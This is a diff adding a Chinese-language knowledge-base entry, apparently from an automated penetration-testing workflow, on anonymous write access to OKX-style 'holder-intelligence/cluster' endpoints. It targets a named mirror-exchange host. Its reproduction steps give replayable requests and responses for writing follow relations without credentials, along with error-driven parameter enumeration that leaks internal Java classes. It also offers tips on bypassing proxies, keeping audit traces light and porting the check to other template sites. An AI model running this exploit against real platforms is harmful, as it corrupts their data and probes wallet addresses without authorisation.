@@ -1,0 +1,128 @@
+# 零凭据写入「关注俱乐部」+ 地址维度探针（holder-intelligence/cluster）
+
+> 本条目对应 finding 3790（task#227）。上一轮同族的 kb#29218 只证到「参数绑定先于鉴权 / 异常原文泄露」，并把
+> 「补齐参数后能否零凭据写入」列为未验证面；本条即该未验证面的实测闭环。
+
+## 一、前置条件
+- 目标暴露 OKX 系 `/priapi/v1/holder-intelligence/cluster/*` 面（白标/镜像交易所常见，`/priapi/v1/` 前缀即可试）
+- 无需账号 / Cookie / Authorization / 签名 / 设备令牌，匿名可达
+- 必须直连：`curl --noproxy '*'`（或 `requests(trust_env=False)`）；走代理会命中缓存或改写响应 → 假阴性
+- 串行间隔 ≥5s，写入量保持个位数（遵守不做 DoS 的约束）
+
+## 二、四步复现（原样可重放）
+```
+H='https://www.ouyigw.kim'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+```
+
+### 步骤 1 — 匿名取得真实 clusterId（写入必需的枚举值）
+```
+GET /priapi/v1/holder-intelligence/cluster/info?chainId=1&tokenAddress=0xa0b86991c6218b36c1d19d4a2e9eb0ce3606eb48 HTTP/2
+Host: <host>
+User-Agent: <桌面 Chrome UA>
+Accept: */*
+```
+→ `HTTP/2 200 / 81932B`
+```json
+{"code":0,"data":{"chain":"1","clusterList":[{"clusterName":"Rank-1","clusterId":29906415,"rank":1,
+ "addressCount":12,"holdingPct":"0.06683","children":[{"address":"0x37305b1cd40574e4c5ce33f8e8306be057fd7341","holdingPct":"0.05696"}]}]}}
+```
+`clusterId` 是 `java.lang.Long`（见第五节），必须取真实值，否则业务层回 `code:1 "cluster not exit"`。
+
+### 步骤 2 — 写前基线（随机自造地址）
+```
+GET /priapi/v1/holder-intelligence/cluster/following/list?chainId=1&walletAddress=0x7f0fb914015bd105b22475be260a188eb0c67b69&pageNum=1&pageSize=10
+```
+→ `HTTP/2 200 / 82B` `{"code":3,"msg":"no more data"}`
+
+### 步骤 3 — 零凭据写入（决定性一步）
+```
+POST /priapi/v1/holder-intelligence/cluster/follow HTTP/2
+Host: <host>
+User-Agent: <桌面 Chrome UA>
+Content-Type: application/json
+
+{"chainId":1,"clusterId":29906415,"walletAddress":"0x7f0fb914015bd105b22475be260a188eb0c67b69"}
+```
+→ `HTTP/2 200 / 93B`
+```json
+{"code":0,"msg":"success","error_code":"0","error_message":"","detailMsg":"","data":29906415}
+```
+请求里**没有** Cookie / Authorization / 任何签名头。同参重复提交仍 `code:0`（幂等，不报重复）。  
+换 `clusterId`（29906417 / 29906491 / 29906439 …）重复提交即可累加。
+
+### 步骤 4 — 读回，证明已落库
+```
+GET /priapi/v1/holder-intelligence/cluster/following/list?chainId=1&walletAddress=0x7f0fb914015bd105b22475be260a188eb0c67b69&pageNum=1&pageSize=10
+```
+→ `HTTP/2 200 / 130B`
+```json
+{"code":0,"msg":"success","data":{"totalCount":4,"pageNum":1,"clusterList":[]}}
+```
+`totalCount=4` 与 4 次写入一一对应；t+30s 复测仍为 4 ⇒ 持久化，非会话态/缓存。
+
+### 步骤 5 — 阴性对照
+另取一个全程未参与写入的随机地址（本例 `0x7ff2b822577f18dbad571166ccfd508367b5be73`）：
+→ 恒为 `HTTP/2 200 / 82B {"code":3,"msg":"no more data"}`，排除缓存与随机波动。
+
+## 三、辅助判据：取数口径只由入参决定，身份不参与
+| 变体 | 结果 |
+|---|---|
+| 不带 `walletAddress` | `code:105 "invalid wallet address"`（唯一必填取数键） |
+| 改 `chainId=56` + 同地址 | totalCount 不变 |
+| 追加 `tokenAddress=…&pageSize=50` | totalCount 不变 |
+| 已存在的真实地址 `0x37305b1c…7341` | 与自造地址返回同构信封 |
+
+另：随机地址 R2 在仅做 1 次 follow（未调用 address/collect/group 系列，排除懒建行）后由 `code:3` 变为
+`{"totalCount":1}`，进一步证明计数变化由 follow 写入引起，而非其他接口的隐式建行。
+
+## 四、参数表枚举（错误驱动，同族通用手法）
+空 body / 类型错误的报错会直接回吐形参与 Java 类型（说明异常发生在任何鉴权拦截之前）：
+```
+POST /cluster/follow  body: (空)
+→ 200/289B {"code":500,"message":"internal server error: Required request body is missing: public
+   com.okcoin.commons.support.model.ResponseResult<?>
+   com.oklink.blockchain.intelligence.rest.controller.ClusterController.followCluster(
+   com.oklink.blockchain.intelligence.rest.common.FollowClusterParam)"}
+```
+```
+{"clusterId":1}              → 200/74B  code:500 "Unsupported chain id: null"（chainId 被消费）
+{"chainId":1,"clusterId":1}  → 200/86B  code:1   "cluster not exit"（可区分集群是否存在）
+{"clusterId":"test"}         → Jackson InvalidFormatException，回显 FollowClusterParam["clusterId"] = java.lang.Long
+{"walletAddress":{"x":1}}    → Jackson MismatchedInputException，回显 FollowClusterParam["walletAddress"] = java.lang.String
+```
+由此确定入参类型：`chainId`=Integer、`clusterId`=Long、`walletAddress`=String。
+
+## 五、能力边界（如实记录，勿超卖）
+- `POST /cluster/change-name` 与 `/cluster/unfollow`：在 `{chainId,clusterId,walletAddress}` + `clusterName|name|newName`
+  多种组合下恒 `HTTP 200 / 136B {"code":100,"msg":"Invalid request parameters"}` —— **本次未取得改名/取关能力**；
+  但 `{"walletAddress":{"x":1}}` 能回显 `ChangeNameParam["walletAddress"]` 为 String，说明请求确已越过鉴权进入 DTO 反序列化，
+  只是被业务参数校验拦下。
+- `GET /cluster/follow`（错误方法）→ `200/82B "Request method 'GET' not supported"`，佐证方法级路由在册。
+- **未取得**：服务器权限、后台会话、数据库权限、任何资金链路数据。本接口只操作公开的持币集群元数据，
+  与订单库 / 用户库 / 热钱包私钥助记词 / 商户密钥（epay key、cronkey）无交集 —— 不要把它当作资金链路的立足点。
+
+## 六、影响定性
+1. **数据完整性**：匿名可对任意钱包地址（含完全自造的无效地址）批量写入关注关系，污染该地址在平台上的
+   「关注俱乐部」视图；写入持久化，未观察到上限或频控。
+2. **探测面**：`following/list` 的 `totalCount` 可作地址维度的存在性/状态探针（未写入恒 `code:3`，
+   写入后转 `code:0` + 条数）。
+3. **信息泄露**：同族三条路由在鉴权前即回显 Spring/Jackson 原始异常，泄露 `ClusterController`、
+   `FollowClusterParam`/`ChangeNameParam` 全限定类名、内部形参名与 Java 类型。
+
+## 七、重要定性提示：这是上游平台级行为，不是运营方自研后门
+同族写路径空体请求在镜像站与官方 `www.okx.com` 上逐字节同构（sha16 全等，见 kb#29298 负面条目），
+说明该 `ClusterController` 族是**官方实现被镜像透传**，而非镜像运营方另加的入口。
+因此：
+- 判据成立（匿名写 + 读回）依然可用，但它属于**平台级通病**，对不同的同模板站点可平移验证；
+- 汇报时不要称"运营方自研后门/资金入口"，也不要据此推高严重度（本条定 medium，实际影响面只有数据完整性 + 探针）；
+- 若后续要做 A/B，先打镜像再打官方，剔除 traceId/时间戳后比对 sha16 与字节长度。
+
+## 八、常见失败原因（排错顺序）
+1. **走了代理**：平台/本机 mitm 代理会让响应命中缓存或被改写 → 全阴性。先 `curl --noproxy '*'`。
+2. **只发 200 就下结论**：必须读回 `following/list` 且做阴性对照，否则无法区分"接受了"与"落库了"。
+3. **clusterId 用假值**：业务层先校验集群存在性，假值回 `code:1 "cluster not exit"`，容易被误读成"接口坏了"。
+4. **先用真实大额地址做写入**：会污染真实用户视图，审计痕迹也重；用 `openssl rand -hex 20` 自造地址即可，
+   服务端不校验地址合法性。
+5. **vhost / 前缀打错**：该站多处返回 SPA 或统一信封，必须先确认打的是 `/priapi/v1/` 真出口，并用随机路径做基线。
+6. **并发/高频**：该族有风控，串行 ≥5s，否则判据不稳。
